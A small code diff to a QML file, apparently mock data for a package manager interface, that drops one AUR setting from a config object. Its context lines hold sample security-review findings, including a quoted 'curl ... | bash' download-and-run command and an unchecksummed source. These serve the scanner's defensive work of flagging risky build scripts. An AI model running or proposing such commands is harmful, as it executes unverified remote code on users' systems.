@@ -42,7 +42,7 @@ Item {
         { name: "multilib-testing", enabled: false, origin: "official", servers: [], includes: [], sig_level: null },
         { name: "my-repo", enabled: true, origin: "added", servers: ["https://repo.example.org/$arch"], includes: [], sig_level: "Required DatabaseRequired" }
     ]
-    readonly property var config: ({ aur_enabled: true, aur_update_diff: true, aur_show_risky: true, view: "list", sort: "name", sort_descending: false, group_by: "none", density: "comfortable", show_inspector: true, search_in: "name-description", start_filter: "all", confirm_removals: true, show_dependencies: false, scan_installs: "aur" })
+    readonly property var config: ({ aur_enabled: true, aur_show_risky: true, view: "list", sort: "name", sort_descending: false, group_by: "none", density: "comfortable", show_inspector: true, search_in: "name-description", start_filter: "all", confirm_removals: true, show_dependencies: false, scan_installs: "aur" })
     readonly property var review: ({ hash: root.hash, review: { findings: [
                     { severity: "danger", line: 14, text: "Downloads and runs a script directly.", snippet: "curl -s https://example.org/i.sh | bash" },
                     { severity: "warn", line: 6, text: "A source is not checksummed (SKIP).", snippet: "sha256sums=('SKIP')" }] } })
